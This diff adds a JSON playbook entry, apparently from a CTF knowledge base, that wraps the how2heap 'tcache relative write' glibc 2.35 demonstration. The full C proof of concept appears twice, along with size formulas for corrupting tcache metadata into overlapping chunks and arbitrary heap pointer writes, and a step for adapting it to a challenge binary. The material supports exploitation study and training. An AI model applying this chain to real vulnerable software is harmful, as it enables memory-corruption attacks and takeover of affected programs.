@@ -1,0 +1,184 @@
+{
+  "id": "pwn-tech-how2heap-10a2f6ee1a3a",
+  "technique_id": "TECH-DE69C42CDC8BBBAB",
+  "name": "Tcache Relative Write — how2heap glibc 2.35",
+  "category": "pwn",
+  "schema_category": "pwn",
+  "subcategory": "heap",
+  "platform": "how2heap glibc 2.35",
+  "difficulty": "hard",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "glibc malloc",
+    "tcache",
+    "fastbin",
+    "unsorted bin",
+    "large bin"
+  ],
+  "description": "This document demonstrates TCache relative write technique Reference: https://d4r30.github.io/heap-exploit/2025/11/25/tcache-relative-write.html Objectives: - To write a semi-arbitrary (or possibly fully arbitrary) value into an arbitrary location on heap - To write the pointer of an attacker-controlled chunk into an arbitrary location on heap. Cause: UAF/Overflow Applicable versions: GLIBC >=2.30 Prerequisites: - The ability to write a large value (>64) on an arbitrary location - Libc leak - Ability to malloc/free with sizes higher than TCache maximum chunk size (0x408) Summary: The core concept of \"TCache relative writing\" is around the fact that when the allocator is recording a tcache chunk in `tcache_perthread_struct` (tcache metadata), it does not enforce enough check and restraint on the computed tcachebin indice (`tc_idx`), thus WHERE the tcachebin count and head pointer will be written are not restricted by the allocator by any means. The allocator treats extended bin indices as valid in both `tcache_put` and `tcache_get` scenarios. If we're somehow able to write a huge value on one of the fields of mp_ (tcache_bins from malloc_par), by requesting a chunk size higher than ",
+  "concept": "This document demonstrates TCache relative write technique Reference: https://d4r30.github.io/heap-exploit/2025/11/25/tcache-relative-write.html Objectives: - To write a semi-arbitrary (or possibly fully arbitrary) value into an arbitrary location on heap - To write the pointer of an attacker-controlled chunk into an arbitrary location on heap. Cause: UAF/Overflow Applicable versions: GLIBC >=2.30",
+  "objective": "Understand and adapt the Tcache Relative Write — how2heap glibc 2.35 allocator technique.",
+  "prerequisites": [],
+  "indicators": [
+    "heap challenge",
+    "allocator metadata corruption",
+    "overlapping chunks",
+    "tcache/fastbin/unsorted bin manipulation"
+  ],
+  "flag_method": {},
+  "lessons_learned": [
+    "Technique: Tcache Relative Write — how2heap glibc 2.35.",
+    "The glibc version determines which checks and metadata layouts apply."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "shellphish/how2heap",
+    "url": "https://github.com/shellphish/how2heap/blob/0205b88e1da730f582de259f59638b10da4956e7/glibc_2.35/tcache_relative_write.c",
+    "author": "shellphish",
+    "license": "see repository",
+    "path": "glibc_2.35/tcache_relative_write.c",
+    "commit": "0205b88e1da730f582de259f59638b10da4956e7",
+    "source_urls": [
+      "https://github.com/shellphish/how2heap/blob/0205b88e1da730f582de259f59638b10da4956e7/glibc_2.35/tcache_relative_write.c"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/shellphish/how2heap/blob/0205b88e1da730f582de259f59638b10da4956e7/glibc_2.35/tcache_relative_write.c"
+  ],
+  "source_repository": "shellphish/how2heap",
+  "author": "shellphish",
+  "license": "see repository",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Converted from a how2heap C demonstration; the PoC was not executed.",
+    "evidence": "",
+    "updated_at": "2026-11-27T17:30:08.328597+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Converted from a how2heap C demonstration; the PoC was not executed.",
+  "when": {
+    "signals": [
+      "heap",
+      "allocator",
+      "how2heap",
+      "pwn"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "understand-primitive",
+      "phase": "analysis",
+      "title": "Understand the allocator primitive",
+      "action": "This document demonstrates TCache relative write technique Reference: https://d4r30.github.io/heap-exploit/2025/11/25/tcache-relative-write.html Objectives: - To write a semi-arbitrary (or possibly fully arbitrary) value into an arbitrary location on heap - To write the pointer of an attacker-controlled chunk into an arbitrary location on heap. Cause: UAF/Overflow Applicable versions: GLIBC >=2.30 Prerequisites: - The ability to write a large value (>64) on an arbitrary location - Libc leak - Ability to malloc/free with sizes higher than TCache maximum chunk size (0x408) Summary: The core concept of \"TCache relative writing\" is around the fact that when the allocator is recording a tcache chunk in `tcache_perthread_struct` (tcache metadata), it does not enforce enough check and restraint on the computed tcachebin indice (`tc_idx`), thus WHERE the tcachebin count and head pointer will be written are not restricted by the allocator by any means. The allocator treats extended bin indices as valid in both `tcache_put` and `tcache_get` scenarios. If we're somehow able to write a huge value on one of the fields of mp_ (tcache_bins from malloc_par), by requesting a chunk size higher than",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "compile-demo",
+      "phase": "exploitation",
+      "title": "Compile and run the demonstration",
+      "action": "Compile against the matching glibc and run the PoC. Observe the chunk states and the resulting overlap/arbitrary write.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gcc -g -o demo tcache_relative_write.c && ./demo",
+      "code": "#include <stdio.h>\n#include <stdlib.h>\n#include <assert.h>\n#include <malloc.h>\n\nint main(void)\n{\n    /*\n     * This document demonstrates TCache relative write technique\n     * Reference: https://d4r30.github.io/heap-exploit/2025/11/25/tcache-relative-write.html\n     *\n     * Objectives: \n     *   - To write a semi-arbitrary (or possibly fully arbitrary) value into an arbitrary location on heap\n     *   - To write the pointer of an attacker-controlled chunk into an arbitrary location on heap.\n     * \n     * Cause: UAF/Overflow\n     * Applicable versions: GLIBC >=2.30\n     *\n     * Prerequisites:\n     * \t - The ability to write a large value (>64) on an arbitrary location\n     * \t - Libc leak\n     * \t - Ability to malloc/free with sizes higher than TCache maximum chunk size (0x408)\n     *\n     * Summary: \n     * The core concept of \"TCache relative writing\" is around the fact that when the allocator is recording \n     * a tcache chunk in `tcache_perthread_struct` (tcache metadata), it does not enforce enough check and \n     * restraint on the computed tcachebin indice (`tc_idx`), thus WHERE the tcachebin count and head \n     * pointer will be written are not restricted by the allocator by any means. The allocator treats extended \n     * bin indices as valid in both `tcache_put` and `tcache_get` scenarios. If we're somehow able to write a \n     * huge value on one of the fields of mp_ (tcache_bins from malloc_par), by requesting \n     * a chunk size higher than TCache range, we can control the place that a **tcachebin pointer** and \n     * **counter** is going to be written. Considering the fact that a `tcache_perthread_struct` is normally \n     * placed on heap, one can perform a *TCache relative write* on an arbitrary point located after the tcache \n     * metadata chunk (Even on `tcache->entries` list to poison tcache metadata). By writing the new freed tcache \n     * chunk's pointer, we can combine this technique with other techniques like tcache poisoning or fastbin corruption \n     * and to trigger a heap leak. By writing the new counter, we can poison `tcache->entries`, write semi-arbitrary decimals\n     * into an arbitrary location of heap, with the right amount of mallocs and frees. With all these combined, one is \n     * able to create impactful chains of exploits, using this technique as their foundation.\n     *\n     * PoC written by D4R30 (Mahdyar Bahrami)\n     *\n    */\n\n    setbuf(stdout, NULL);\n    \n    printf(\"This file demonstrates TCache relative write, a technique used to achieve arbitrary decimal writing and chunk pointer arbitrary write on heap.\\n\");\n    printf(\"The technique takes advantage of the fact that the allocator does not enforce appropriate restraints on the computed tcache indices (tc_idx)\\n\");\n    printf(\"As a prerequisite, we should be capable of writing a large value (anything larger than 64) on an arbitrary location, which in our case is mp_.tcache_bins\\n\\n\");    \n\n    unsigned long *p1 = malloc(0x410);\t// The chunk that we can overflow or have a UAF on\n    unsigned long *p2 = malloc(0x100);\t// The target chunk used to demonstrate chunk overlap\n    size_t p2_orig_size = p2[-1];\n    \n    free(p1);\t// In this PoC, we use p1 simply for a libc leak\n\n    /* VULNERABILITY */\n\n    printf(\"First of all, you need to write a large value on mp_.tcache_bins, to bypass the tcache indice check.\\n\");\n    printf(\"This can be done by techniques that have unsortedbin attack's similar impact, like largebin attack, fastbin_reverse_into_tcache and house_of_mind_fastbins\\n\");\n    \n    // --- Step 1: Write a huge value into mp_.tcache_bins ---\n    // You should have the ability to write a huge value on an arbitrary location; this doesn't necessarily\n    // mean a full arbitrary write. Writing any value larger than 64 would suffice.\n    // This could be done in a program-specific way, or by a UAF/Overflow in target program. By a UAF/Overflow,\n    // you can use techniques like largebin attack, fastbin_reverse_into_tcache and house of mind (fastbins).\n\n    unsigned long *mp_tcache_bins = (void*)p1[0] - 0x918;   // Relative computation of &mp_.tcache_bins\n    printf(\"&mp_.tcache_bins: %p\\n\", mp_tcache_bins);\n\n    *mp_tcache_bins = 0x7fffffffffff;\t// Write a large value into mp_.tcache_bins\n    printf(\"mp_.tcache_bins is now set to a large value. This enables us to pass the only check on tc_idx\\n\\n\");\n\n    // Note: If we're also capable of making mp_.tcache_count a large value along with mp_.tcache_bins, we can\n    // trigger a fully arbitrary decimal writing. In the normal case, with just mp_tcache_bins set to a large value,\n    // what we can write into target is limited to a range of [0,7].  \n    printf(\"If you're also capable of setting mp_.tcache_count to a large value, you can possibly achieve a *fully* arbitrary write.\\n\");\n\n    /* END VULNERABILITY */\n\n    /*\n     * The idea is to craft a precise `tc_idx` such that, when it is used by `tcache_put`, the resulting write of \n     * tcachebin pointer and its counter occurs beyond the bounds of `tcache_perthread_struct` (which is on heap) \n     * and into our target location. This is done by requesting a chunk with the right amount of size and then \n     * freeing it. To compute the right size, we have to consider `csize2tidx` and the pointer arithmetic within \n     * `tcache_put` when it comes to indexing. The only check that can stop us from out-of-bounds writing is the \n     * `tc_idx < mp_.tcache_bins` check, which can get bypassed by writing a large value on `mp_.tcache_bins` (Which \n     * we already did in step 1)   \n    */\n\n    // --- Step 2: Compute the correct chunk size to malloc and then free --- \n    /*\n     * The next step is to acquire the exact chunk size (nb) we should malloc and free to trick tcache_put into \n     * writing the counter or pointer variable on the desired location.\n     * To precisely calculate the size, we first have to understand how a tc_idx (tcache index) is calculated. A tc_idx\n     * is computed by the csize2tidx macro. Here's its defenition:\n    \n      # define csize2tidx(x) (((x) - MINSIZE + MALLOC_ALIGNMENT - 1) / MALLOC_ALIGNMENT)\n    \n     * If we let `nb` be the internal form of the freeing chunk size, `MALLOC_ALIGNMENT=0x10`, and `MINSIZE=0x20` then:\n     * tc_index = (nb - 0x20 + 0x10 -1) / 0x10 = (nb - 0x11) / 0x10\n     * Because tc_index is an integer: tc_index = (nb-16)/16 - 1\n     * So if `nb = 0x20` (least chunk size), then `tc_index = 0`, if `nb = 0x30`, then `tc_index = 1`, and so on.\n     * With some knowledge of C pointer arithmetic, we can predict the location of the tcachebin pointer & counter \n     * write, just by having `nb` on our hands:\n     \n     * unsigned long *ptr_write_loc = (void*)(&tcache->entries) + 8*tc_index = (void*)(&tcache->entries) + (nb-16)/2 - 8\n     * unsigned long *counter_write_loc = (void*)(&tcache->counts) + 2*tc_index = (void*)(&tcache->counts) + (nb-16)/8 - 2\n    \n     * Note: Here `tcache` is just symbol for a pointer to the heap-allocated `tcache_perthread_struct`\n     * In other words: \n     \n       * Location we want to overwrite with tcache pointer = tcache_entries location + (nb-16)/2 - 8\n       * Location we want to overwrite with the counter = tcache_counts location + (nb-16)/8 - 2\n     \n     * Note: To compute nb, you don't need to have absolute addresses for tcache_perthread_struct and the chosen location;\n     * only the difference between these two locations is required.\n     * So: \n         - For a chunk pointer arbitrary write: nb = 2*(delta+8)+16\n\t - For a counter arbitrary write: nb = 8*(delta+2)+16 \n     \n     * For example, if the tcache structure is allocated at `0x555555559000`, and you want to overwrite a half-word \n     * (`++counts[tc_index]`) at `0x5555555596b8`: \n     * delta = 0x5555555596b8 - (&tcache->counts) = 0x5555555596b8 - 0x555555559010 = 0x6a8\n     * Even if ASLR is on, the delta would always be `0x6a8`. So no heap-leak is required.\n    */\n\n    // --- Step 3: Combine with other techniques to create impactful attack chains ---\n    // In this PoC, we trigger a chunk overlapping and pointer arbitrary write to introduce the two main primitives.\n    //\n    // Note: Overlapping chunk attack & pointer arbitrary write are just two possible use cases here. You can come up with wide \n    // range of other possible attack chains, using tcache relative write as their foundation. It is obvious that you can \n    // write arbitrary decimal values, by requesting and freeing the same chunk multiple times; overlapping chunk attack is\n    // just one simple way to use that. \n\n    // ---------------------------------\n    // | Ex: Trigger chunk overlapping |\n    // ---------------------------------\n    // To see the counter arbitrary write in practice, let's assume that we want to write counter on p2->size and make chunk p2 \n    // a very large chunk, so that it overlaps the next chunks.   \n    // First of all, we need to compute delta, then put it into the formula we discussed to get nb.\n    printf(\"--- Chunk overlapping attack ---\\n\");\n    printf(\"Now, our goal is to make a large overlapping chunk. We already allocated two chunks: p1(%p) and p2(%p)\\n\", p1, p2);\n    printf(\"The goal is to corrupt p2->size to make it an overlapping chunk. The original usable size of p2 is: 0x%lx\\n\", p2_orig_size);\n    printf(\"To trigger tcache relative write in a way that p2->size is corrupted, we need to compute the exact chunk size(nb) to malloc and free\\n\");\n    printf(\"We use this formula: nb = 8*(delta+2)+16\\n\");\n\n    void *tcache_counts = (void*)p1 - 0x290; \t// Get tcache->counts\t\n    unsigned long delta = ((void*)p2 - 6) - tcache_counts;\n\n    // Based on the formula above: nb = 8*(delta+2)+16\n    unsigned long nb = 8*(delta+2)+16;\n\n    // That's it! Now we exactly know what chunk size we should request to trigger counter write on our target\n    unsigned long *p = malloc(nb-0x10);\t\n    \n    // Trigger TCache relative write\n    free(p);\n    \n    // Now lets see if p2's size is changed\n    assert(p2[-1] > p2_orig_size);\n    printf(\"p2->size after tcache relative write is: 0x%lx\\n\\n\", p2[-1]);\n\n    // Now we can free p2 and later recover it with a larger request\n    free(p2);\n    p = malloc(0x10100); \n\n    // Lets see if the new returned pointer equals p2 \n    assert(p == p2);\n\n    // -------------------------------------\n    // | Ex: Chunk pointer arbitrary write |\n    // -------------------------------------\n    // Now to further demonstrate the power of tcache-relative write, lets relative write a freeing chunk\n    // pointer into an arbitrary location. This can be used for tcache poisoning, fastbin corruption,  \n    // House of Lore, etc.\n    printf(\"--- Chunk pointer arbitrary write ---\\n\");\n    printf(\"To demonstrate the chunk pointer arbitrary write capability, our goal is to write a freeing chunk pointer at p2->fd\\n\");\n    printf(\"We use the formula nb = 2*(delta+8)+16\");\n\n    // Compute delta (The difference between &p1->fd and &tcache->entries)\n    void *tcache_entries = (void*)p1 - 0x210;  // Compute &tcache->entries\n    delta = (void*)p1 - tcache_entries;\n\n    // Based on the formulas we discussed above: nb = 2*(delta+8)+16\n    nb = 2*(delta+8)+16; \n\n    printf(\"We should request and free a chunk of size 0x%lx\\n\", nb-0x10);\n    p = malloc(nb-0x10); \n\n    // Trigger tcache relative write (Write freeing pointer into p1->fd)\n    printf(\"Freeing p (%p) to trigger relative write.\\n\", p);\n    free(p);\n\n    assert(p1[0] == (unsigned long)p);\n    printf(\"p1->fd is now set to p, the chunk that we just freed.\\n\");\n\n    // tcache poisoning, fastbin corruption (<2.32 only with tcache relative write), house of lore, etc....\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "The demo prints the corrupted state or the achieved overlap/write.",
+      "next_step": "",
+      "fallback": "Build with the matching glibc version and run under gdb/pwndbg.",
+      "risk": "low"
+    },
+    {
+      "id": "adapt-target",
+      "phase": "exploitation",
+      "title": "Adapt the primitive to the challenge",
+      "action": "Map the same allocator state to the target binary. Account for glibc version, tcache counts, safe-linking, and available leaks.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gdb ./chall",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A controlled overlap, arbitrary write, or tcache poisoning in the target.",
+      "next_step": "",
+      "fallback": "Re-check the glibc version and allocator layout; adjust chunk sizes and ordering.",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "understand-primitive",
+      "phase": "analysis",
+      "title": "Understand the allocator primitive",
+      "action": "This document demonstrates TCache relative write technique Reference: https://d4r30.github.io/heap-exploit/2025/11/25/tcache-relative-write.html Objectives: - To write a semi-arbitrary (or possibly fully arbitrary) value into an arbitrary location on heap - To write the pointer of an attacker-controlled chunk into an arbitrary location on heap. Cause: UAF/Overflow Applicable versions: GLIBC >=2.30 Prerequisites: - The ability to write a large value (>64) on an arbitrary location - Libc leak - Ability to malloc/free with sizes higher than TCache maximum chunk size (0x408) Summary: The core concept of \"TCache relative writing\" is around the fact that when the allocator is recording a tcache chunk in `tcache_perthread_struct` (tcache metadata), it does not enforce enough check and restraint on the computed tcachebin indice (`tc_idx`), thus WHERE the tcachebin count and head pointer will be written are not restricted by the allocator by any means. The allocator treats extended bin indices as valid in both `tcache_put` and `tcache_get` scenarios. If we're somehow able to write a huge value on one of the fields of mp_ (tcache_bins from malloc_par), by requesting a chunk size higher than",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "compile-demo",
+      "phase": "exploitation",
+      "title": "Compile and run the demonstration",
+      "action": "Compile against the matching glibc and run the PoC. Observe the chunk states and the resulting overlap/arbitrary write.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gcc -g -o demo tcache_relative_write.c && ./demo",
+      "code": "#include <stdio.h>\n#include <stdlib.h>\n#include <assert.h>\n#include <malloc.h>\n\nint main(void)\n{\n    /*\n     * This document demonstrates TCache relative write technique\n     * Reference: https://d4r30.github.io/heap-exploit/2025/11/25/tcache-relative-write.html\n     *\n     * Objectives: \n     *   - To write a semi-arbitrary (or possibly fully arbitrary) value into an arbitrary location on heap\n     *   - To write the pointer of an attacker-controlled chunk into an arbitrary location on heap.\n     * \n     * Cause: UAF/Overflow\n     * Applicable versions: GLIBC >=2.30\n     *\n     * Prerequisites:\n     * \t - The ability to write a large value (>64) on an arbitrary location\n     * \t - Libc leak\n     * \t - Ability to malloc/free with sizes higher than TCache maximum chunk size (0x408)\n     *\n     * Summary: \n     * The core concept of \"TCache relative writing\" is around the fact that when the allocator is recording \n     * a tcache chunk in `tcache_perthread_struct` (tcache metadata), it does not enforce enough check and \n     * restraint on the computed tcachebin indice (`tc_idx`), thus WHERE the tcachebin count and head \n     * pointer will be written are not restricted by the allocator by any means. The allocator treats extended \n     * bin indices as valid in both `tcache_put` and `tcache_get` scenarios. If we're somehow able to write a \n     * huge value on one of the fields of mp_ (tcache_bins from malloc_par), by requesting \n     * a chunk size higher than TCache range, we can control the place that a **tcachebin pointer** and \n     * **counter** is going to be written. Considering the fact that a `tcache_perthread_struct` is normally \n     * placed on heap, one can perform a *TCache relative write* on an arbitrary point located after the tcache \n     * metadata chunk (Even on `tcache->entries` list to poison tcache metadata). By writing the new freed tcache \n     * chunk's pointer, we can combine this technique with other techniques like tcache poisoning or fastbin corruption \n     * and to trigger a heap leak. By writing the new counter, we can poison `tcache->entries`, write semi-arbitrary decimals\n     * into an arbitrary location of heap, with the right amount of mallocs and frees. With all these combined, one is \n     * able to create impactful chains of exploits, using this technique as their foundation.\n     *\n     * PoC written by D4R30 (Mahdyar Bahrami)\n     *\n    */\n\n    setbuf(stdout, NULL);\n    \n    printf(\"This file demonstrates TCache relative write, a technique used to achieve arbitrary decimal writing and chunk pointer arbitrary write on heap.\\n\");\n    printf(\"The technique takes advantage of the fact that the allocator does not enforce appropriate restraints on the computed tcache indices (tc_idx)\\n\");\n    printf(\"As a prerequisite, we should be capable of writing a large value (anything larger than 64) on an arbitrary location, which in our case is mp_.tcache_bins\\n\\n\");    \n\n    unsigned long *p1 = malloc(0x410);\t// The chunk that we can overflow or have a UAF on\n    unsigned long *p2 = malloc(0x100);\t// The target chunk used to demonstrate chunk overlap\n    size_t p2_orig_size = p2[-1];\n    \n    free(p1);\t// In this PoC, we use p1 simply for a libc leak\n\n    /* VULNERABILITY */\n\n    printf(\"First of all, you need to write a large value on mp_.tcache_bins, to bypass the tcache indice check.\\n\");\n    printf(\"This can be done by techniques that have unsortedbin attack's similar impact, like largebin attack, fastbin_reverse_into_tcache and house_of_mind_fastbins\\n\");\n    \n    // --- Step 1: Write a huge value into mp_.tcache_bins ---\n    // You should have the ability to write a huge value on an arbitrary location; this doesn't necessarily\n    // mean a full arbitrary write. Writing any value larger than 64 would suffice.\n    // This could be done in a program-specific way, or by a UAF/Overflow in target program. By a UAF/Overflow,\n    // you can use techniques like largebin attack, fastbin_reverse_into_tcache and house of mind (fastbins).\n\n    unsigned long *mp_tcache_bins = (void*)p1[0] - 0x918;   // Relative computation of &mp_.tcache_bins\n    printf(\"&mp_.tcache_bins: %p\\n\", mp_tcache_bins);\n\n    *mp_tcache_bins = 0x7fffffffffff;\t// Write a large value into mp_.tcache_bins\n    printf(\"mp_.tcache_bins is now set to a large value. This enables us to pass the only check on tc_idx\\n\\n\");\n\n    // Note: If we're also capable of making mp_.tcache_count a large value along with mp_.tcache_bins, we can\n    // trigger a fully arbitrary decimal writing. In the normal case, with just mp_tcache_bins set to a large value,\n    // what we can write into target is limited to a range of [0,7].  \n    printf(\"If you're also capable of setting mp_.tcache_count to a large value, you can possibly achieve a *fully* arbitrary write.\\n\");\n\n    /* END VULNERABILITY */\n\n    /*\n     * The idea is to craft a precise `tc_idx` such that, when it is used by `tcache_put`, the resulting write of \n     * tcachebin pointer and its counter occurs beyond the bounds of `tcache_perthread_struct` (which is on heap) \n     * and into our target location. This is done by requesting a chunk with the right amount of size and then \n     * freeing it. To compute the right size, we have to consider `csize2tidx` and the pointer arithmetic within \n     * `tcache_put` when it comes to indexing. The only check that can stop us from out-of-bounds writing is the \n     * `tc_idx < mp_.tcache_bins` check, which can get bypassed by writing a large value on `mp_.tcache_bins` (Which \n     * we already did in step 1)   \n    */\n\n    // --- Step 2: Compute the correct chunk size to malloc and then free --- \n    /*\n     * The next step is to acquire the exact chunk size (nb) we should malloc and free to trick tcache_put into \n     * writing the counter or pointer variable on the desired location.\n     * To precisely calculate the size, we first have to understand how a tc_idx (tcache index) is calculated. A tc_idx\n     * is computed by the csize2tidx macro. Here's its defenition:\n    \n      # define csize2tidx(x) (((x) - MINSIZE + MALLOC_ALIGNMENT - 1) / MALLOC_ALIGNMENT)\n    \n     * If we let `nb` be the internal form of the freeing chunk size, `MALLOC_ALIGNMENT=0x10`, and `MINSIZE=0x20` then:\n     * tc_index = (nb - 0x20 + 0x10 -1) / 0x10 = (nb - 0x11) / 0x10\n     * Because tc_index is an integer: tc_index = (nb-16)/16 - 1\n     * So if `nb = 0x20` (least chunk size), then `tc_index = 0`, if `nb = 0x30`, then `tc_index = 1`, and so on.\n     * With some knowledge of C pointer arithmetic, we can predict the location of the tcachebin pointer & counter \n     * write, just by having `nb` on our hands:\n     \n     * unsigned long *ptr_write_loc = (void*)(&tcache->entries) + 8*tc_index = (void*)(&tcache->entries) + (nb-16)/2 - 8\n     * unsigned long *counter_write_loc = (void*)(&tcache->counts) + 2*tc_index = (void*)(&tcache->counts) + (nb-16)/8 - 2\n    \n     * Note: Here `tcache` is just symbol for a pointer to the heap-allocated `tcache_perthread_struct`\n     * In other words: \n     \n       * Location we want to overwrite with tcache pointer = tcache_entries location + (nb-16)/2 - 8\n       * Location we want to overwrite with the counter = tcache_counts location + (nb-16)/8 - 2\n     \n     * Note: To compute nb, you don't need to have absolute addresses for tcache_perthread_struct and the chosen location;\n     * only the difference between these two locations is required.\n     * So: \n         - For a chunk pointer arbitrary write: nb = 2*(delta+8)+16\n\t - For a counter arbitrary write: nb = 8*(delta+2)+16 \n     \n     * For example, if the tcache structure is allocated at `0x555555559000`, and you want to overwrite a half-word \n     * (`++counts[tc_index]`) at `0x5555555596b8`: \n     * delta = 0x5555555596b8 - (&tcache->counts) = 0x5555555596b8 - 0x555555559010 = 0x6a8\n     * Even if ASLR is on, the delta would always be `0x6a8`. So no heap-leak is required.\n    */\n\n    // --- Step 3: Combine with other techniques to create impactful attack chains ---\n    // In this PoC, we trigger a chunk overlapping and pointer arbitrary write to introduce the two main primitives.\n    //\n    // Note: Overlapping chunk attack & pointer arbitrary write are just two possible use cases here. You can come up with wide \n    // range of other possible attack chains, using tcache relative write as their foundation. It is obvious that you can \n    // write arbitrary decimal values, by requesting and freeing the same chunk multiple times; overlapping chunk attack is\n    // just one simple way to use that. \n\n    // ---------------------------------\n    // | Ex: Trigger chunk overlapping |\n    // ---------------------------------\n    // To see the counter arbitrary write in practice, let's assume that we want to write counter on p2->size and make chunk p2 \n    // a very large chunk, so that it overlaps the next chunks.   \n    // First of all, we need to compute delta, then put it into the formula we discussed to get nb.\n    printf(\"--- Chunk overlapping attack ---\\n\");\n    printf(\"Now, our goal is to make a large overlapping chunk. We already allocated two chunks: p1(%p) and p2(%p)\\n\", p1, p2);\n    printf(\"The goal is to corrupt p2->size to make it an overlapping chunk. The original usable size of p2 is: 0x%lx\\n\", p2_orig_size);\n    printf(\"To trigger tcache relative write in a way that p2->size is corrupted, we need to compute the exact chunk size(nb) to malloc and free\\n\");\n    printf(\"We use this formula: nb = 8*(delta+2)+16\\n\");\n\n    void *tcache_counts = (void*)p1 - 0x290; \t// Get tcache->counts\t\n    unsigned long delta = ((void*)p2 - 6) - tcache_counts;\n\n    // Based on the formula above: nb = 8*(delta+2)+16\n    unsigned long nb = 8*(delta+2)+16;\n\n    // That's it! Now we exactly know what chunk size we should request to trigger counter write on our target\n    unsigned long *p = malloc(nb-0x10);\t\n    \n    // Trigger TCache relative write\n    free(p);\n    \n    // Now lets see if p2's size is changed\n    assert(p2[-1] > p2_orig_size);\n    printf(\"p2->size after tcache relative write is: 0x%lx\\n\\n\", p2[-1]);\n\n    // Now we can free p2 and later recover it with a larger request\n    free(p2);\n    p = malloc(0x10100); \n\n    // Lets see if the new returned pointer equals p2 \n    assert(p == p2);\n\n    // -------------------------------------\n    // | Ex: Chunk pointer arbitrary write |\n    // -------------------------------------\n    // Now to further demonstrate the power of tcache-relative write, lets relative write a freeing chunk\n    // pointer into an arbitrary location. This can be used for tcache poisoning, fastbin corruption,  \n    // House of Lore, etc.\n    printf(\"--- Chunk pointer arbitrary write ---\\n\");\n    printf(\"To demonstrate the chunk pointer arbitrary write capability, our goal is to write a freeing chunk pointer at p2->fd\\n\");\n    printf(\"We use the formula nb = 2*(delta+8)+16\");\n\n    // Compute delta (The difference between &p1->fd and &tcache->entries)\n    void *tcache_entries = (void*)p1 - 0x210;  // Compute &tcache->entries\n    delta = (void*)p1 - tcache_entries;\n\n    // Based on the formulas we discussed above: nb = 2*(delta+8)+16\n    nb = 2*(delta+8)+16; \n\n    printf(\"We should request and free a chunk of size 0x%lx\\n\", nb-0x10);\n    p = malloc(nb-0x10); \n\n    // Trigger tcache relative write (Write freeing pointer into p1->fd)\n    printf(\"Freeing p (%p) to trigger relative write.\\n\", p);\n    free(p);\n\n    assert(p1[0] == (unsigned long)p);\n    printf(\"p1->fd is now set to p, the chunk that we just freed.\\n\");\n\n    // tcache poisoning, fastbin corruption (<2.32 only with tcache relative write), house of lore, etc....\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "The demo prints the corrupted state or the achieved overlap/write.",
+      "next_step": "",
+      "fallback": "Build with the matching glibc version and run under gdb/pwndbg.",
+      "risk": "low"
+    },
+    {
+      "id": "adapt-target",
+      "phase": "exploitation",
+      "title": "Adapt the primitive to the challenge",
+      "action": "Map the same allocator state to the target binary. Account for glibc version, tcache counts, safe-linking, and available leaks.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gdb ./chall",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A controlled overlap, arbitrary write, or tcache poisoning in the target.",
+      "next_step": "",
+      "fallback": "Re-check the glibc version and allocator layout; adjust chunk sizes and ordering.",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "gdb",
+    "pwndbg",
+    "gef",
+    "pwntools",
+    "glibc"
+  ],
+  "playbook_type": "technique",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T17:30:08.328641+00:00",
+  "updated_at": "2026-11-27T17:30:08.328642+00:00"
+}
